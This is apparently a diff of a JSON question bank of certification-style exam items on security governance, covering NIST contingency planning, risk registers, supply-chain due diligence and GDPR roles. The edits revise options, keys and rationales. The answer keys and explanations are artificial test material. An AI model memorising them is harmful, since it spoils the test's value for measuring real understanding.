@@ -94,7 +94,7 @@
     "term_id": "T5.1-002",
     "point": "T5.1-002.pur",
     "format": "single",
-    "level": 1,
+    "level": 2,
     "setting": "neutral",
     "stem": "Why does a federal cyber defense agency publish ongoing security alerts and advisories for participating organizations?",
     "enemies": [
@@ -104,23 +104,23 @@
     "answers": [
       {
         "id": "A",
-        "text": "To certify commercial vendor hardware modules for procurement",
-        "rationale": "Hardware certification is handled by formal testing laboratories rather than operational advisory bulletins."
+        "text": "To certify vendor hardware modules for procurement",
+        "rationale": "Hardware certification is conducted by accredited cryptographic testing laboratories."
       },
       {
         "id": "B",
-        "text": "To replace internal configuration management and patch testing",
-        "rationale": "External bulletins inform defenders of threats instead of executing internal change validation workflows."
+        "text": "To replace internal patch testing and change review",
+        "rationale": "Internal configuration management validates system updates before production rollout."
       },
       {
         "id": "C",
-        "text": "To maintain situational awareness across the enterprise",
-        "rationale": "Publishing security alerts and advisories keeps defenders informed of current threats to maintain situational awareness."
+        "text": "To maintain continuous situational awareness across member enterprises",
+        "rationale": "Publishing ongoing security alerts and advisories keeps defenders informed of active threats to maintain situational awareness. Timely awareness allows security teams to prioritize mitigations before exploitation spreads."
       },
       {
         "id": "D",
-        "text": "To enforce contractual service availability penalties on suppliers",
-        "rationale": "Advisory notices share timely threat updates rather than administering commercial vendor contract remedies."
+        "text": "To enforce commercial uptime penalties on suppliers",
+        "rationale": "Administering uptime penalties is handled through vendor contract management."
       }
     ],
     "key": [
@@ -231,28 +231,30 @@
     "level": 1,
     "setting": "neutral",
     "stem": "Which term describes the set of safeguards applicable to an information system to meet legal, regulatory, or policy requirements?",
-    "enemies": [],
+    "enemies": [
+      "T51018"
+    ],
     "ref_label": "NIST Computer Security Resource Center Glossary, term \"control baseline\" — Glossary entry",
     "answers": [
       {
         "id": "A",
         "text": "Threat model",
-        "rationale": "A threat model identifies potential adversaries and attack paths rather than listing required system safeguards."
+        "rationale": "A threat model identifies potential adversaries and attack paths across system boundaries."
       },
       {
         "id": "B",
         "text": "Control baseline",
-        "rationale": "A control baseline is the set of controls applicable to information or a system to meet legal, regulatory, or policy requirements."
+        "rationale": "The NIST CSRC Glossary defines a control baseline as the set of controls applicable to information or a system to meet legal, regulatory, or policy requirements. Organizations start from this baseline before tailoring safeguards to local mission conditions."
       },
       {
         "id": "C",
         "text": "Risk register",
-        "rationale": "A risk register tracks identified risks and treatment decisions rather than defining the applicable safeguard set."
+        "rationale": "A risk register tracks identified exposure scenarios, owners, and treatment decisions."
       },
       {
         "id": "D",
         "text": "System asset inventory",
-        "rationale": "An asset inventory catalogs hardware and software items rather than specifying required compliance safeguards."
+        "rationale": "An asset inventory catalogs hardware, software, and data components within scope."
       }
     ],
     "key": [
@@ -326,7 +328,8 @@
     "stem": "When a password is used exclusively as part of a multi-factor authentication process under NIST SP 800-63B-4, what minimum length applies?",
     "enemies": [
       "L51007",
-      "L51035"
+      "L51035",
+      "T51021"
     ],
     "ref_label": "NIST SP 800-63B-4, Digital Identity Guidelines: Authentication and Authenticator Management (July 2025) — Section 3.1.1.2, Password Verifiers",
     "answers": [
@@ -765,7 +768,7 @@
     "format": "place",
     "level": 3,
     "setting": "neutral",
-    "stem": "Place the appropriate contingency plan into each scenario slot to reflect NIST SP 800-34 Revision 1 scope distinctions.",
+    "stem": "A continuity coordinator reviews four resilience activities across a multi-site enterprise. Place the appropriate NIST SP 800-34 Revision 1 planning artifact into each operational slot.",
     "enemies": [
       "L30166",
       "L30167",
@@ -779,42 +782,55 @@
       },
       {
         "id": "S2",
-        "text": "Restore operability of the core database server at an alternate processing site"
+        "text": "Restore core database servers at an alternate facility after fire denies primary building access"
       },
       {
         "id": "S3",
-        "text": "Keep core mission workflows operating during and immediately after a supply disruption"
+        "text": "Correlate enterprise applications with critical mission processes before drafting recovery procedures"
       },
       {
         "id": "S4",
-        "text": "Rebuild computer facility infrastructure after a fire denies primary building access"
+        "text": "Coordinate containment and eradication steps after ransomware encrypts branch workstations"
       }
     ],
     "tokens": [
       {
         "id": "T1",
-        "text": "Business Continuity Plan"
+        "text": "Business Continuity Plan (BCP)"
       },
       {
         "id": "T2",
-        "text": "Disaster Recovery Plan"
+        "text": "Disaster Recovery Plan (DRP)"
+      },
+      {
+        "id": "T3",
+        "text": "Business Impact Analysis (BIA)"
+      },
+      {
+        "id": "T4",
+        "text": "Cyber Incident Response Plan"
       }
     ],
-    "reusable_targets": true,
+    "reusable_targets": false,
     "key": {
       "S1": "T1",
       "S2": "T2",
-      "S3": "T1",
-      "S4": "T2"
+      "S3": "T3",
+      "S4": "T4"
     },
     "rationales": {
-      "S1": "Sustaining ongoing payroll and billing functions during an outage falls under mission-process continuity.",
-      "S2": "Restoring a target application or server at an alternate site is an information system-focused restoration effort.",
-      "S3": "Maintaining essential organizational workflows during and after a disruption is the core purpose of continuity planning.",
-      "S4": "Addressing major physical facility loss that denies primary infrastructure access for an extended period requires site recovery."
+      "S1": "Sustaining ongoing payroll and customer billing functions during a prolonged regional outage is the core scope of mission-process continuity. Under NIST SP 800-34 Revision 1, this artifact focuses on keeping essential organizational operations running during and after a disruption.",
+      "S2": "Restoring core database servers at an alternate facility after a major physical fire requires system-focused restoration. NIST SP 800-34 Revision 1 defines this artifact for major physical disruptions that deny primary facility infrastructure access for an extended period.",
+      "S3": "Correlating enterprise applications with critical mission processes establishes recovery priorities before any recovery runbooks are written. NIST SP 800-34 Revision 1 identifies this prerequisite study as the step that links technical systems to essential services.",
+      "S4": "Containing and eradicating active ransomware across branch workstations addresses a malicious security event. Coordinating rapid detection, containment, and eradication actions belongs to specialized cyber response procedures."
     },
     "hardness": null,
-    "logit": null
+    "logit": null,
+    "key_terms": [
+      "Operational",
+      "Resilience",
+      "Reviews"
+    ]
   },
   {
     "id": "L51022",
@@ -1591,28 +1607,30 @@
     "level": 2,
     "setting": "neutral",
     "stem": "An operations team maintains an internal document listing the sequential actions staff follow to rotate server certificates and verify service startup. Which governance document type does this artifact represent?",
-    "enemies": [],
+    "enemies": [
+      "T51019"
+    ],
     "ref_label": "NIST SP 800-12 Rev. 1, An Introduction to Information Security (June 2017) — Section 5.1, Standards, Guidelines, and Procedures",
     "answers": [
       {
         "id": "A",
         "text": "Organizational policy",
-        "rationale": "An organizational policy sets high-level management intent and governance directives rather than step-by-step operational actions for a specific task."
+        "rationale": "An organizational policy sets high-level management intent and broad governance directives."
       },
       {
         "id": "B",
         "text": "Security procedure",
-        "rationale": "NIST SP 800-12 Revision 1 defines procedures as detailed steps to be followed to accomplish security-related tasks such as rotating server certificates."
+        "rationale": "NIST SP 800-12 Revision 1 defines procedures as detailed steps to be followed to accomplish security-related tasks such as rotating server certificates. Documenting these sequential actions ensures staff execute recurring operations consistently."
       },
       {
         "id": "C",
         "text": "Advisory guideline",
-        "rationale": "An advisory guideline offers flexible recommendations and best practices rather than concrete sequential actions to execute a specific task."
+        "rationale": "An advisory guideline offers flexible recommendations and voluntary best practices."
       },
       {
         "id": "D",
         "text": "Technical standard",
-        "rationale": "A technical standard mandates uniform specifications or configurations across systems rather than listing the ordered actions to perform a task."
+        "rationale": "A technical standard mandates uniform specifications or configurations across systems."
       }
     ],
     "key": [
@@ -1939,7 +1957,8 @@
     "setting": "neutral",
     "stem": "What is the primary purpose of maintaining a centralized cybersecurity risk register?",
     "enemies": [
-      "L04214"
+      "L04214",
+      "T52014"
     ],
     "ref_label": "NIST IR 8286, Integrating Cybersecurity and Enterprise Risk Management (ERM) (October 2020) — Executive Summary",
     "answers": [
@@ -1989,23 +2008,23 @@
     "answers": [
       {
         "id": "A",
-        "text": "Aggregate raw sensor alerts into a security information and event platform",
-        "rationale": "A SIEM collects operational telemetry rather than serving as an enterprise risk communication vehicle for leadership."
+        "text": "Aggregate sensor alerts into an event platform",
+        "rationale": "A SIEM collects operational security telemetry for real-time threat detection."
       },
       {
         "id": "B",
-        "text": "Standardize quarterly compliance questionnaires across external auditors",
-        "rationale": "External audit questionnaires assess compliance checkpoints rather than coordinating ongoing internal risk activities."
+        "text": "Standardize audit questionnaires for assessors",
+        "rationale": "External audit questionnaires assess periodic compliance checkpoints."
       },
       {
         "id": "C",
-        "text": "Maintain a shared risk register for enterprise decision makers",
-        "rationale": "NISTIR 8286 Section 2.1 defines the cybersecurity risk register as a formal communication vehicle for sharing and coordinating risk activities for ERM decision makers."
+        "text": "Maintain a shared cybersecurity risk register for enterprise decision makers",
+        "rationale": "NISTIR 8286 Section 2.1 defines the cybersecurity risk register as a formal communication vehicle for sharing and coordinating risk activities for ERM decision makers. Consolidating division entries into one register eliminates inconsistent tracking during executive reviews."
       },
       {
         "id": "D",
-        "text": "Consolidate vulnerability scan schedules under a single change board",
-        "rationale": "Aligning scan schedules manages technical execution rather than unifying risk reporting for governance reviews."
+        "text": "Consolidate scan schedules under a change board",
+        "rationale": "Aligning vulnerability scan schedules manages technical operations and maintenance windows."
       }
     ],
     "key": [
@@ -2121,7 +2140,7 @@
     "format": "match",
     "level": 3,
     "setting": "neutral",
-    "stem": "An organization sets its tolerance ceiling at moderate impact and low likelihood. Match each assessed finding to whether accepting the exposure is appropriate.",
+    "stem": "Leadership caps acceptable exposure at moderate impact with low probability. Pair each scenario below with the fitting NIST SP 800-39 response strategy.",
     "enemies": [
       "T52011"
     ],
@@ -2129,49 +2148,55 @@
     "left": [
       {
         "id": "1",
-        "text": "An internal lunch calendar carries low likelihood of disruption and low operational impact."
+        "text": "An internal lunch calendar carries low likelihood of disruption and negligible operational impact."
       },
       {
         "id": "2",
-        "text": "A public payment gateway shows high likelihood of compromise and high financial impact."
+        "text": "A proposed unencrypted legacy telemetry pilot carries critical exposure with no feasible compensating control."
       },
       {
         "id": "3",
-        "text": "A lobby weather display has low likelihood of tampering and minor impact."
+        "text": "A public portal shows high credential-stuffing exposure that can be lowered below threshold by enforcing MFA."
       },
       {
         "id": "4",
-        "text": "A patient records portal faces high likelihood of unauthorized exposure and severe impact."
+        "text": "A regional logistics firm purchases a specialized policy shifting catastrophic breach liability to an external underwriter."
       }
     ],
     "right": [
       {
         "id": "A",
-        "text": "Within tolerance for acceptance"
+        "text": "Risk acceptance"
       },
       {
         "id": "B",
-        "text": "Outside tolerance for acceptance"
+        "text": "Risk avoidance"
+      },
+      {
+        "id": "C",
+        "text": "Risk mitigation"
+      },
+      {
+        "id": "D",
+        "text": "Risk transfer"
       }
     ],
-    "reusable_targets": true,
+    "reusable_targets": false,
     "key": {
       "1": "A",
       "2": "B",
-      "3": "A",
-      "4": "B"
+      "3": "C",
+      "4": "D"
     },
     "rationales": {
-      "1": "Low likelihood paired with low impact stays below the ceiling, making acceptance appropriate.",
-      "2": "High likelihood and high financial impact exceed the stated ceiling, so acceptance is unsuitable.",
-      "3": "Low likelihood and minor impact remain comfortably below the stated ceiling.",
-      "4": "Severe impact combined with high likelihood surpasses the ceiling and requires a stronger response."
+      "1": "Low likelihood paired with negligible impact stays well below the stated organizational ceiling. NIST SP 800-39 identifies retaining exposure without extra controls as the proper response when risk falls within tolerance.",
+      "2": "Critical exposure with no feasible safeguard exceeds the tolerance ceiling and warrants canceling the pilot altogether. NIST SP 800-39 states that eliminating the underlying activity is appropriate when exposure surpasses organizational tolerance.",
+      "3": "Deploying multifactor authentication directly lowers credential-stuffing likelihood until the remaining exposure meets the ceiling. Reducing exposure through targeted safeguards is the core objective of this response.",
+      "4": "Purchasing an external underwriting policy shifts the financial liability of a catastrophic breach to another organization. Moving responsibility for financial loss to an external party fulfills this response strategy."
     },
     "hardness": null,
     "logit": null,
     "key_terms": [
-      "Likelihood",
-      "Accepting",
       "Impact"
     ]
   },
@@ -2415,29 +2440,30 @@
     "setting": "neutral",
     "stem": "Which concept defines the types and amount of exposure, on a broad level, that an organization is willing to accept while pursuing value?",
     "enemies": [
-      "L52040"
+      "L52040",
+      "T52012"
     ],
     "ref_label": "NIST Computer Security Resource Center Glossary, term \"risk appetite\" — Glossary entry",
     "answers": [
       {
         "id": "A",
         "text": "Control baseline",
-        "rationale": "A control baseline lists required safeguards rather than broad willingness to accept exposure."
+        "rationale": "A control baseline specifies the minimum required safeguards applicable to an information system."
       },
       {
         "id": "B",
         "text": "Threat landscape",
-        "rationale": "The threat landscape describes external adversaries rather than organizational willingness to accept exposure."
+        "rationale": "The threat landscape describes external adversaries, capabilities, and prevailing attack trends."
       },
       {
         "id": "C",
-        "text": "Risk appetite",
-        "rationale": "The cited glossary defines this term as the broad types and amount of exposure an organization is willing to accept in pursuit of value."
+        "text": "Enterprise risk appetite",
+        "rationale": "The NIST CSRC Glossary defines risk appetite as the types and amount of exposure, on a broad level, that an organization is willing to accept in pursuit of value. Senior leadership sets this boundary to guide strategy and operational risk decisions."
       },
       {
         "id": "D",
         "text": "Exposure factor",
-        "rationale": "Exposure factor estimates percentage asset loss rather than broad organizational willingness to accept exposure."
+        "rationale": "Exposure factor estimates the percentage of an asset's value lost from a single threat event."
       }
     ],
     "key": [
@@ -2499,7 +2525,7 @@
     "format": "place",
     "level": 3,
     "setting": "neutral",
-    "stem": "A security analyst documents four exposure measurements for a financial application. Place the matching label into each slot to distinguish baseline posture from exposure measured with existing controls.",
+    "stem": "During an annual banking review, a governance specialist categorizes four NISTIR 8286 exposure concepts. Drag the fitting label into each description slot.",
     "enemies": [
       "L52024",
       "T52007"
@@ -2508,50 +2534,54 @@
     "slots": [
       {
         "id": "1",
-        "text": "Exposure calculated for an internet-facing portal before any firewall or authentication controls are counted"
+        "text": "Baseline exposure calculated for an internet-facing portal before any firewall or authentication controls are counted"
       },
       {
         "id": "2",
-        "text": "Exposure recorded for a payroll database after encryption and role-based access controls are active"
+        "text": "Present exposure recorded for a payroll database reflecting active encryption and role-based access controls"
       },
       {
         "id": "3",
-        "text": "Unmitigated baseline exposure of a file transfer service prior to applying safeguards"
+        "text": "Remaining exposure left on a trading service after planned tokenization and network segmentation are deployed"
       },
       {
         "id": "4",
-        "text": "Ongoing exposure of a customer portal reflecting active patching and multifactor authentication"
+        "text": "Broad level of enterprise exposure established by senior leadership to guide business-unit decisions"
       }
     ],
     "tokens": [
       {
         "id": "A",
-        "text": "Current risk"
+        "text": "Inherent risk"
       },
       {
         "id": "B",
-        "text": "Inherent risk"
+        "text": "Current risk"
+      },
+      {
+        "id": "C",
+        "text": "Residual risk"
+      },
+      {
+        "id": "D",
+        "text": "Risk appetite"
       }
     ],
-    "reusable_targets": true,
+    "reusable_targets": false,
     "key": {
-      "1": "B",
-      "2": "A",
-      "3": "B",
-      "4": "A"
+      "1": "A",
+      "2": "B",
+      "3": "C",
+      "4": "D"
     },
     "rationales": {
-      "1": "Measuring exposure before counting any controls captures the baseline posture.",
-      "2": "Accounting for active encryption and access controls reflects the present mitigated posture.",
-      "3": "Evaluating a service prior to safeguards establishes its unmitigated baseline posture.",
-      "4": "Reflecting active patching and multifactor controls describes the present mitigated posture."
+      "1": "Measuring exposure before counting any firewalls or authentication safeguards captures the unmitigated baseline posture. NISTIR 8286 distinguishes this pre-control baseline from exposure measured with active safeguards.",
+      "2": "Evaluating the payroll database with active encryption and role-based access controls already operating reflects the present risk state. NISTIR 8286 uses this register element to track ongoing exposure under existing controls.",
+      "3": "Quantifying the exposure that persists after planned tokenization and segmentation are implemented measures what still remains. Security teams document this post-treatment remainder so leadership can formally accept or further treat it.",
+      "4": "Setting the broad enterprise willingness to pursue or retain exposure is an executive governance directive. NISTIR 8286 assigns this top-level guidepost to the organization's most senior leadership."
     },
     "hardness": null,
-    "logit": null,
-    "key_terms": [
-      "Application",
-      "Financial"
-    ]
+    "logit": null
   },
   {
     "id": "L52027",
@@ -2649,28 +2679,30 @@
     "level": 1,
     "setting": "neutral",
     "stem": "Which quantitative metric represents the total expected monetary loss for a threat scenario over a twelve-month period?",
-    "enemies": [],
+    "enemies": [
+      "T52013"
+    ],
     "ref_label": "NIST IR 8286A, Identifying and Estimating Cybersecurity Risk for Enterprise Risk Management (November 2021) — Section 2.2.4",
     "answers": [
       {
         "id": "A",
         "text": "Annualized loss expectancy (ALE)",
-        "rationale": "The cited guidance defines this metric as the total loss for a risk over an annual period."
+        "rationale": "NISTIR 8286A defines annualized loss expectancy as the total expected loss for a risk over an annual period. Multiplying single-event loss by yearly frequency allows leadership to compare threat exposure against annual control costs."
       },
       {
         "id": "B",
         "text": "Single loss expectancy (SLE)",
-        "rationale": "This figure measures expected loss from one event rather than cumulative yearly loss."
+        "rationale": "This figure estimates the expected financial impact from a single adverse occurrence."
       },
       {
         "id": "C",
         "text": "Maximum tolerable downtime (MTD)",
-        "rationale": "This threshold defines the longest acceptable service outage rather than yearly financial loss."
+        "rationale": "This continuity threshold defines the longest acceptable duration for a service outage."
       },
       {
         "id": "D",
         "text": "Mean time to recover (MTTR)",
-        "rationale": "This metric tracks average restoration speed rather than total annual financial loss."
+        "rationale": "This operational metric tracks the average elapsed time required to restore a failed system."
       }
     ],
     "key": [
@@ -2922,29 +2954,30 @@
     "setting": "neutral",
     "stem": "Under NISTIR 8286, which authority sets an enterprise's broad willingness to accept exposure, and what purpose does it serve?",
     "enemies": [
-      "L52022"
+      "L52022",
+      "T52012"
     ],
     "ref_label": "NIST IR 8286, Integrating Cybersecurity and Enterprise Risk Management (ERM) (October 2020) — Executive Summary",
     "answers": [
       {
         "id": "A",
         "text": "The organization's most senior leaders establish it to guide decisions such as setting strategy and selecting objectives",
-        "rationale": "NISTIR 8286 states risk appetite is established by the organization's most senior-level leadership and serves as the guidepost for decisions such as setting strategy and selecting objectives."
+        "rationale": "NISTIR 8286 states risk appetite is established by the organization's most senior-level leadership and serves as the guidepost for decisions such as setting strategy and selecting objectives. Placing this authority at the executive level ensures business units operate within unified enterprise boundaries."
       },
       {
         "id": "B",
         "text": "Business-unit managers establish it to define acceptable variance around operational performance targets",
-        "rationale": "Acceptable variance around specific operational targets describes risk tolerance rather than enterprise risk appetite."
+        "rationale": "Acceptable variance around specific operational targets describes risk tolerance."
       },
       {
         "id": "C",
         "text": "System owners establish it to document prioritized threat scenarios and assigned remediation actions",
-        "rationale": "Tracking prioritized scenarios and assigned actions is the role of a risk register rather than enterprise risk appetite."
+        "rationale": "Tracking prioritized threat scenarios and assigned remediation actions is the role of a risk register."
       },
       {
         "id": "D",
         "text": "Compliance officers establish it to track mandatory regulatory attestation schedules and audit findings",
-        "rationale": "Tracking regulatory attestations and audit findings is a compliance management function rather than enterprise risk appetite."
+        "rationale": "Tracking regulatory attestation schedules and audit findings is an operational compliance function."
       }
     ],
     "key": [
@@ -3013,18 +3046,18 @@
     "answers": [
       {
         "id": "A",
-        "text": "Request for proposals (RFP)",
-        "rationale": "This solicitation communicates buyer requirements to prospective contractors and invites competitive proposals in a negotiated acquisition."
+        "text": "Request for proposals (RFP) notice",
+        "rationale": "Under 48 CFR Part 15, a request for proposals communicates buyer requirements to prospective contractors and invites formal bids in a negotiated acquisition. Issuing this solicitation enables structured technical and cost evaluation across competing vendors."
       },
       {
         "id": "B",
-        "text": "Request for information (RFI)",
-        "rationale": "An RFI gathers market, price, or delivery details during early planning when the buyer does not yet plan to award a contract."
+        "text": "Request for information (RFI) inquiry",
+        "rationale": "An RFI gathers market, price, or delivery details during early planning before a buyer plans to award a contract."
       },
       {
         "id": "C",
         "text": "Non-disclosure agreement (NDA)",
-        "rationale": "An NDA restricts signatories from disclosing specified confidential materials rather than soliciting contractor bids."
+        "rationale": "An NDA restricts signatories from disclosing specified confidential materials shared during business discussions."
       },
       {
         "id": "D",
@@ -3142,29 +3175,30 @@
     "setting": "neutral",
     "stem": "What is the primary purpose of conducting pre-award due diligence on a prospective supplier?",
     "enemies": [
-      "L53031"
+      "L53031",
+      "T53011"
     ],
     "ref_label": "NIST SP 800-161 Rev. 1 (update 1), Cybersecurity Supply Chain Risk Management Practices for Systems and Organizations (November 2024) — Section 3.1.1, Acquisition in the C-SCRM Strategy and Implementation Plan",
     "answers": [
       {
         "id": "A",
         "text": "Drafting detailed network architecture diagrams for internal deployment teams",
-        "rationale": "Architecture diagrams guide internal implementation rather than vetting an external supplier before selection."
+        "rationale": "Architecture diagrams guide internal implementation and system topology design."
       },
       {
         "id": "B",
         "text": "Enforcing non-disclosure restrictions on retired engineering personnel",
-        "rationale": "Confidentiality agreements govern how personnel handle sensitive materials rather than evaluating prospective vendors."
+        "rationale": "Confidentiality agreements govern how personnel protect proprietary materials."
       },
       {
         "id": "C",
         "text": "Scheduling quarterly tabletop drills for incident response coordinators",
-        "rationale": "Tabletop exercises test internal incident readiness rather than reviewing a prospective supplier prior to award."
+        "rationale": "Tabletop exercises test internal incident coordination readiness."
       },
       {
         "id": "D",
         "text": "Informing bidder responsibility determinations and assessing risk posture",
-        "rationale": "Pre-award due diligence informs determinations about a bidder's responsibility and identifies and assesses the bidder's risk posture."
+        "rationale": "NIST SP 800-161 Revision 1 states that pre-award due diligence informs determinations about a bidder's responsibility and identifies and assesses the bidder's risk posture. Gathering this evidence before contract award prevents onboarding high-risk suppliers."
       }
     ],
     "key": [
@@ -3192,23 +3226,23 @@
     "answers": [
       {
         "id": "A",
-        "text": "Organizational conflict of interest",
-        "rationale": "An organizational conflict of interest arises when outside activities or relationships make a party unable or potentially unable to give impartial assistance or advice."
+        "text": "Organizational conflict of interest issue",
+        "rationale": "Under 48 CFR 2.101, an organizational conflict of interest arises when outside activities or relationships make a party unable or potentially unable to give impartial assistance or advice. Identifying these conflicts early protects acquisition integrity and objective vendor evaluation."
       },
       {
         "id": "B",
-        "text": "Single-source vendor lock-in dependency",
-        "rationale": "Vendor lock-in concerns difficulty switching providers rather than impaired impartiality during acquisition."
+        "text": "Single-source vendor lock-in dependency risk",
+        "rationale": "Vendor lock-in concerns technical or commercial difficulty when switching away from an incumbent provider."
       },
       {
         "id": "C",
-        "text": "Cross-border data residency restriction",
-        "rationale": "Data residency restrictions govern where regulated records may be stored or transferred across borders."
+        "text": "Cross-border data residency law",
+        "rationale": "Data residency restrictions govern where regulated records may be stored or transferred across national borders."
       },
       {
         "id": "D",
-        "text": "Unplanned service availability disruption",
-        "rationale": "Availability disruptions reflect operational outages rather than biased advisory relationships."
+        "text": "Unplanned service outage event",
+        "rationale": "Availability disruptions reflect operational system outages caused by hardware, software, or infrastructure failures."
       }
     ],
     "key": [
@@ -3557,28 +3591,30 @@
     "level": 1,
     "setting": "neutral",
     "stem": "Which contractual provision obligates a third-party processor to permit and assist with inspections conducted by the controller or an independent examiner?",
-    "enemies": [],
+    "enemies": [
+      "T53012"
+    ],
     "ref_label": "Regulation (EU) 2016/679 (GDPR) — Article 28(3)(h)",
     "answers": [
       {
         "id": "A",
-        "text": "Service-credit remediation schedule",
-        "rationale": "Service-credit schedules compensate customers for downtime rather than granting inspection access."
+        "text": "Service-credit schedule",
+        "rationale": "Service-credit schedules compensate customers financially when uptime falls below contracted levels."
       },
       {
         "id": "B",
-        "text": "Mutual indemnification stipulation",
-        "rationale": "Indemnification provisions allocate legal liability for damages rather than authorizing controller inspections."
+        "text": "Indemnification clause",
+        "rationale": "Indemnification provisions allocate legal and financial liability for covered third-party damages."
       },
       {
         "id": "C",
-        "text": "Automatic renewal notice provision",
-        "rationale": "Renewal notice provisions govern contract extension timelines rather than compliance verification access."
+        "text": "Auto-renewal provision",
+        "rationale": "Renewal notice provisions govern contract extension windows and termination deadlines."
       },
       {
         "id": "D",
-        "text": "Right-to-audit clause",
-        "rationale": "A right-to-audit clause obligates a processor to allow for and contribute to audits and inspections by the controller or another auditor."
+        "text": "Binding right-to-audit clause",
+        "rationale": "Under GDPR Article 28(3)(h), a right-to-audit clause obligates a processor to allow for and contribute to audits and inspections conducted by the controller or another mandated auditor. Including this clause ensures the controller can independently verify third-party data protection safeguards."
       }
     ],
     "key": [
@@ -3688,7 +3724,8 @@
     "stem": "At which stage of an authorized security assessment should the engagement guidelines and testing boundaries be established?",
     "enemies": [
       "L53021",
-      "L53030"
+      "L53030",
+      "T53013"
     ],
     "ref_label": "NIST Computer Security Resource Center Glossary, term \"rules of engagement\" — Glossary entry",
     "answers": [
@@ -3967,34 +4004,35 @@
     "stem": "An acquisition team is evaluating prospective third-party software suppliers under NIST SP 800-161 Revision 1 Section 2. Which TWO objectives does acquisition due diligence fulfill? (Choose two.)",
     "enemies": [
       "L53004",
-      "T53002"
+      "T53002",
+      "T53011"
     ],
     "ref_label": "NIST SP 800-161 Rev. 1, Cybersecurity Supply Chain Risk Management Practices for Systems and Organizations — Section 2 Acquisition and Due Diligence",
     "answers": [
       {
         "id": "A",
         "text": "Benchmarking each supplier's cryptographic throughput under peak transaction loads",
-        "rationale": "Performance benchmarking evaluates technical throughput rather than the core acquisition due diligence objectives in NIST SP 800-161 Revision 1."
+        "rationale": "Performance benchmarking evaluates technical processing capacity under load."
       },
       {
         "id": "B",
         "text": "Informing determinations about each supplier's responsibility",
-        "rationale": "NIST SP 800-161 Revision 1 Section 2 states acquisition due diligence informs determinations about a bidder's responsibility."
+        "rationale": "NIST SP 800-161 Revision 1 Section 2 states acquisition due diligence informs determinations about a bidder's responsibility. Reviewing supplier governance records helps buyers confirm a vendor can meet contractual obligations."
       },
       {
         "id": "C",
         "text": "Verifying each supplier's compatibility with existing identity federation protocols",
-        "rationale": "Protocol compatibility testing is a technical integration check rather than the core purpose of acquisition due diligence."
+        "rationale": "Protocol compatibility testing is a technical integration validation activity."
       },
       {
         "id": "D",
         "text": "Identifying and assessing each supplier's cybersecurity risk posture",
-        "rationale": "NIST SP 800-161 Revision 1 Section 2 states acquisition due diligence identifies and assesses bidders' risk posture."
+        "rationale": "NIST SP 800-161 Revision 1 Section 2 states acquisition due diligence identifies and assesses bidders' risk posture. Evaluating security practices prior to award surfaces supply-chain exposures before deployment."
       },
       {
         "id": "E",
         "text": "Comparing each supplier's multi-year licensing tiers and support response windows",
-        "rationale": "Comparing licensing tiers and support windows is a commercial procurement analysis rather than C-SCRM due diligence."
+        "rationale": "Comparing licensing tiers and support windows is a commercial procurement cost analysis."
       }
     ],
     "n": 2,
@@ -4207,28 +4245,30 @@
     "level": 1,
     "setting": "neutral",
     "stem": "Which term describes issuing a formal statement, based on a decision, that fulfillment of specified requirements has been demonstrated?",
-    "enemies": [],
+    "enemies": [
+      "T54011"
+    ],
     "ref_label": "NIST Computer Security Resource Center Glossary, term \"attestation\" — Glossary entry",
     "answers": [
       {
         "id": "A",
         "text": "Due diligence",
-        "rationale": "Due diligence refers to ongoing investigation and verification activities rather than issuing a formal fulfillment statement."
+        "rationale": "Due diligence refers to ongoing investigation and verification activities performed before a decision."
       },
       {
         "id": "B",
         "text": "Non-repudiation",
-        "rationale": "Non-repudiation provides assurance of the origin or delivery of actions rather than confirming requirement fulfillment."
+        "rationale": "Non-repudiation provides cryptographic assurance of the origin or delivery of actions."
       },
       {
         "id": "C",
-        "text": "Attestation",
-        "rationale": "Attestation is defined as issuing a statement, based on a decision, that specified requirements have been met."
+        "text": "Compliance attestation",
+        "rationale": "The NIST CSRC Glossary defines attestation as the issue of a statement, based on a decision, that fulfillment of specified requirements has been demonstrated. Organizations issue this formal declaration after reviewing supporting audit evidence."
       },
       {
         "id": "D",
         "text": "Accreditation",
-        "rationale": "Accreditation formally recognizes an assessment body or system authorization rather than serving as the general fulfillment statement."
+        "rationale": "Accreditation formally recognizes an assessment body or authorizes an information system to operate."
       }
     ],
     "key": [
@@ -4578,7 +4618,7 @@
     "format": "match",
     "level": 3,
     "setting": "neutral",
-    "stem": "Four organizations participate in handling customer records under Regulation (EU) 2016/679 (General Data Protection Regulation) Article 4. Match each organizational role description to the correct statutory designation.",
+    "stem": "Four parties interact with European customer records under Regulation (EU) 2016/679 (General Data Protection Regulation) Article 4. Match each party description on the left to its statutory designation on the right.",
     "enemies": [
       "T54009"
     ],
@@ -4590,15 +4630,15 @@
       },
       {
         "id": "2",
-        "text": "A payroll vendor calculates monthly tax withholdings strictly under a client company written contract and instructions."
+        "text": "A payroll vendor calculates monthly tax withholdings strictly under a client company's written contract and instructions."
       },
       {
         "id": "3",
-        "text": "A hospital network determines the clinical purposes and electronic systems used to manage patient intake records."
+        "text": "An identified shopper submits a formal request to erase stored loyalty purchase history."
       },
       {
         "id": "4",
-        "text": "A cloud backup provider stores encrypted archive snapshots solely on behalf of a subscribing software firm."
+        "text": "An independent national public agency investigates a reported breach and assesses administrative fines."
       }
     ],
     "right": [
@@ -4609,20 +4649,28 @@
       {
         "id": "B",
         "text": "Processor"
+      },
+      {
+        "id": "C",
+        "text": "Data subject"
+      },
+      {
+        "id": "D",
+        "text": "Supervisory authority"
       }
     ],
-    "reusable_targets": true,
+    "reusable_targets": false,
     "key": {
       "1": "A",
       "2": "B",
-      "3": "A",
-      "4": "B"
+      "3": "C",
+      "4": "D"
     },
     "rationales": {
-      "1": "Deciding what fields to collect and why sets the purposes and means of handling personal records.",
-      "2": "Executing payroll calculations strictly under a client contract means handling personal records on another party behalf.",
-      "3": "Establishing clinical purposes and choosing the systems determines both the purposes and means of processing.",
-      "4": "Maintaining encrypted snapshots solely for a subscribing client means handling personal records on that entity behalf."
+      "1": "Deciding which purchase fields to collect and establishing loyalty retention rules determines both the purposes and means of handling personal records. GDPR Article 4(7) assigns primary statutory accountability to the entity making those determinations.",
+      "2": "Running monthly tax withholdings strictly under a client contract means handling personal records solely on another entity's behalf. GDPR Article 4(8) classifies a contracted service provider acting under documented client instructions in this role.",
+      "3": "An identified natural person whose personal purchase history is being collected and stored holds statutory privacy rights under GDPR. Submitting an erasure request exercises a right granted exclusively to the individual to whom the records relate.",
+      "4": "An independent public agency empowered to investigate breaches and levy administrative fines performs statutory oversight. Member states establish this regulatory body to monitor compliance with GDPR obligations."
     },
     "hardness": null,
     "logit": null
@@ -5010,7 +5058,9 @@
     "level": 2,
     "setting": "neutral",
